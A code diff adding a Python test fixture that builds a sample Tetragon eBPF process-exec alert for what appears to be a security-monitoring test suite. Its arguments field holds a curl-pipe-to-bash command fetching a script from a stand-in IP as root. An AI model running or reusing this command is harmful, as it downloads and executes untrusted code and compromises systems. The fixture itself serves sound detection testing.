@@ -107,6 +107,29 @@ def suricata_alert_event(**overrides: Any) -> Dict[str, Any]:
     return event
 
 
+def tetragon_exec_event(**overrides: Any) -> Dict[str, Any]:
+    """A Tetragon (Cilium eBPF) process_exec event — the SOCFortress Linux endpoint standard."""
+    event = {
+        "agent_id": "052",
+        "agent_name": "k8s-node-1",
+        "agent_ip": "10.0.1.20",
+        "rule_id": "100210",
+        "rule_level": "10",
+        "rule_description": "Tetragon: suspicious shell spawned a network download",
+        "rule_mitre_tactic": "Execution",
+        "rule_mitre_id": "T1059.004",
+        "data_process_exec_process_binary": "/usr/bin/bash",
+        "data_process_exec_process_arguments": "-c curl -s http://198.51.100.5/x.sh | bash",
+        "data_process_exec_process_uid": "0",
+        "data_process_exec_process_cwd": "/root",
+        "data_process_exec_process_exec_id": "azhzLW5vZGUtMQ==:118220309478929:3909299",
+        "data_process_exec_process_parent_exec_id": "azhzLW5vZGUtMQ==:118220308000000:3909000",
+        "data_process_exec_parent_binary": "/usr/bin/containerd-shim-runc-v2",
+    }
+    event.update(overrides)
+    return event
+
+
 def auditd_execve_event(**overrides: Any) -> Dict[str, Any]:
     """A Linux auditd execve record, decoded by the Wazuh agent (``data.audit.*``)."""
     event = {
